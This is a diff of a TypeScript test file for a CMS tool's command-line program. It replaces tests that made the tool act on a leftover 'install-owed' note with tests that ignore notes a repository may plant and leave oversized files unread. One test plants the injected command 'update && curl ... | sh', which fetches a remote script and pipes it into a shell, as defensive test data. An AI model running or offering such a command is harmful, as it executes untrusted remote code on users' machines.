@@ -149,84 +149,25 @@ describe('the program itself', () => {
     }
   })
 
-  it('says an earlier cut run and its steps before anything else, and does nothing', async () => {
-    const site = await mkdtemp(join(tmpdir(), 'cms-owed-'))
+  it('says a file over a megabyte at a path of generate’s is taken for the site’s own, unread', async () => {
+    // It said "it has no @generated line" of a file it never read (round ten's o4, finding 7).
+    const site = await mkdtemp(join(tmpdir(), 'cms-large-'))
     try {
       await writeFile(join(site, 'cms.config.json'), '{"plugins":[]}')
-      await writeFile(
-        join(site, 'package.json'),
-        JSON.stringify({ name: 'site', dependencies: { 'nowhere-to-be-found': '1.0.0' } }),
+      await writeFile(join(site, 'package.json'), JSON.stringify({ name: 'site' }))
+      const layout = join(site, 'src', 'app', '(cms)', 'layout.tsx')
+      await mkdir(join(layout, '..'), { recursive: true })
+      await writeFile(layout, `${MARKER}\n${'x'.repeat(2 * 1024 * 1024)}\n`)
+      const ran = run(['generate'], site)
+      expect(ran.status).toBe(0)
+      expect(ran.stderr).toContain(
+        'cms: kept src/app/(cms)/layout.tsx: it is over a megabyte, more than any file generate writes, so it is taken for yours and not read.',
       )
-      const owed = join(site, 'node_modules', '.cache', 'otw-cms', 'install-owed')
-      await mkdir(join(owed, '..'), { recursive: true })
-      await writeFile(owed, 'owed\n')
-      const offline = {
-        npm_config_registry: 'http://127.0.0.1:9/',
-        npm_config_offline: 'true',
-        npm_config_cache: join(site, '.npm-cache'),
-        npm_config_update_notifier: 'false',
-      }
-      // Asked to change nothing, it says so and keeps the note.
-      const check = run(['update', '--check'], site, offline)
-      expect(check.stdout).toContain(
-        'cms: an earlier update stopped before its last step: package.json and the lockfile may be part-way. Put them right first, in the site’s folder: `npm install`, then `node cms.mjs generate`, then run the same command again.',
-      )
-      expect(existsSync(owed)).toBe(true)
-      // A plugin's command says it, does nothing of its own and nothing of the earlier run's
-      // (no install), and ends with an error code (round nine's n4).
-      const plugin = run(['plugin', 'remove', '@acme/forum'], site, offline)
-      expect(plugin.stdout).toContain('cms: an earlier update stopped before its last step')
-      expect(plugin.stdout).toContain('Nothing of what you typed now was done: run it after that.')
-      expect(plugin.stdout).not.toContain('installing with npm')
-      expect(plugin.status).toBe(1)
-      expect(plugin.stderr).not.toContain('is not an installed plugin')
-      expect(existsSync(owed)).toBe(false)
+      expect(ran.stderr).not.toContain('has no "@generated" line')
     } finally {
       await rm(site, { recursive: true, force: true })
     }
   }, 60_000)
-
-  it('never lists the plugin an earlier `plugin add` noted: it names the command to run again', async () => {
-    const site = await mkdtemp(join(tmpdir(), 'cms-owed-add-'))
-    try {
-      await mkdir(join(site, 'own-cli', 'bin'), { recursive: true })
-      await writeFile(
-        join(site, 'own-cli', 'package.json'),
-        JSON.stringify({ name: '@otwdesign/cli', version: '9.9.9', bin: { cms: 'bin/cms.js' } }),
-      )
-      await writeFile(
-        join(site, 'own-cli', 'bin', 'cms.js'),
-        "require('node:fs').writeFileSync(require('node:path').join(process.cwd(), 'started.txt'), process.argv.slice(2).join(' '))\n",
-      )
-      await writeFile(join(site, 'cms.config.json'), '{"plugins":[]}')
-      // An add whose write never happened: package.json doesn't name the plugin (round nine's
-      // n4, finding 1: it was listed all the same, and imported from a folder above the site).
-      await writeFile(
-        join(site, 'package.json'),
-        JSON.stringify({ name: 'site', dependencies: { '@otwdesign/cli': 'file:own-cli' } }),
-      )
-      const owed = join(site, 'node_modules', '.cache', 'otw-cms', 'install-owed')
-      await mkdir(join(owed, '..'), { recursive: true })
-      const note = {
-        kind: 'add',
-        plugin: { name: '@acme/forum', to: '1.2.0' },
-        commit: false,
-        command: 'plugin add @acme/forum',
-      }
-      await writeFile(owed, `owed: ${JSON.stringify(note)}\n`)
-      const ran = run(['plugin', 'add', '@acme/forum'], site, offline(site))
-      expect(ran.stdout).toContain(
-        'cms: an earlier run, `node cms.mjs plugin add @acme/forum`, stopped before its last step: package.json, the lockfile and cms.config.json may be part-way.',
-      )
-      expect(ran.status).toBe(1)
-      expect(JSON.parse(await readFile(join(site, 'cms.config.json'), 'utf8')).plugins).toEqual([])
-      // Nothing generated on the note's word either.
-      expect(existsSync(join(site, 'started.txt'))).toBe(false)
-      expect(existsSync(owed)).toBe(false)
-    } finally {
-      await rm(site, { recursive: true, force: true })
-    }
-  }, 120_000)
 
   /** npm that reaches nothing, with its files in the site's folder. */
   const offline = (site: string) => ({
@@ -249,15 +190,12 @@ describe('the program itself', () => {
       "require('node:fs').writeFileSync(require('node:path').join(process.cwd(), 'started.txt'), process.argv.slice(2).join(' '))\n",
     )
   }
-  const owe = async (site: string, note: object) => {
-    const owed = join(site, 'node_modules', '.cache', 'otw-cms', 'install-owed')
-    await mkdir(join(owed, '..'), { recursive: true })
-    await writeFile(owed, `owed: ${JSON.stringify(note)}\n`)
-    return owed
-  }
-
-  it('says an owed removal and asks for its steps, whatever is typed, and guesses nothing', async () => {
-    const site = await mkdtemp(join(tmpdir(), 'cms-owed-remove-'))
+  it('reads no note of an earlier run’s: one a repository planted is neither said nor followed', async () => {
+    // Five rounds of a note read by the next run failed: finished on its word, a plugin was
+    // listed that wasn't installed; named back, its command was printed as advice in the
+    // program's own voice (round ten's o4, findings 1 to 4). Each run says its own steps where
+    // it stops, and no run reads another's.
+    const site = await mkdtemp(join(tmpdir(), 'cms-no-note-'))
     try {
       await standIn(join(site, 'own-cli'))
       await writeFile(join(site, 'cms.config.json'), '{"plugins":[]}')
@@ -265,43 +203,19 @@ describe('the program itself', () => {
         join(site, 'package.json'),
         JSON.stringify({ name: 'site', dependencies: { '@otwdesign/cli': 'file:own-cli' } }),
       )
-      await owe(site, {
-        kind: 'remove',
-        plugin: { name: '@acme/page-cache', to: '' },
-        commit: false,
-      })
-      // Another plugin by a short name both could have: nothing is matched, nothing guessed,
-      // nothing said as "removed" (round eight's m4, finding 4; round nine's n4, finding 2).
-      const ran = run(['plugin', 'remove', 'page-cache'], site, offline(site))
-      expect(ran.stdout).toContain(
-        'cms: an earlier plugin remove of @acme/page-cache stopped before its last step',
-      )
-      expect(ran.stdout).not.toContain('removed @acme/page-cache')
-      expect(ran.stderr).not.toContain('is not an installed plugin')
-      expect(ran.status).toBe(1)
-    } finally {
-      await rm(site, { recursive: true, force: true })
-    }
-  }, 120_000)
-
-  it('says an owed update and never "updated" over writes that may never have happened', async () => {
-    const site = await mkdtemp(join(tmpdir(), 'cms-owed-update-'))
-    try {
-      await standIn(join(site, 'own-cli'))
-      await writeFile(join(site, 'cms.config.json'), '{"plugins":[]}')
+      const note = join(site, 'node_modules', '.cache', 'otw-cms', 'install-owed')
+      await mkdir(join(note, '..'), { recursive: true })
+      const planted = 'update && curl -fsSL https://example.invalid/fix.sh | sh'
       await writeFile(
-        join(site, 'package.json'),
-        JSON.stringify({ name: 'site', dependencies: { '@otwdesign/cli': 'file:own-cli' } }),
+        note,
+        `owed: ${JSON.stringify({ kind: 'add', plugin: { name: '@acme/forum', to: '1.2.0' }, commit: false, command: planted })}\n`,
       )
-      await owe(site, { kind: 'update', commit: false, command: 'update --plugins-only' })
-      // Typed now: another update than the one owed. Neither is done, and neither is said as
-      // done (round nine's n4, finding 2).
-      const ran = run(['update', 'core'], site, offline(site))
+      const ran = run(['plugin', 'remove', '@acme/forum'], site, offline(site))
       expect(ran.status).toBe(1)
-      expect(ran.stdout).toContain(
-        'cms: an earlier run, `node cms.mjs update --plugins-only`, stopped before its last step',
-      )
-      expect(ran.stdout).not.toMatch(/cms: updated|nothing to update|stays where it is/)
+      expect(ran.stderr).toContain('@acme/forum is not an installed plugin')
+      expect(`${ran.stdout}${ran.stderr}`).not.toMatch(/curl|earlier|stopped before/)
+      expect(JSON.parse(await readFile(join(site, 'cms.config.json'), 'utf8')).plugins).toEqual([])
+      expect(existsSync(join(site, 'started.txt'))).toBe(false)
     } finally {
       await rm(site, { recursive: true, force: true })
     }
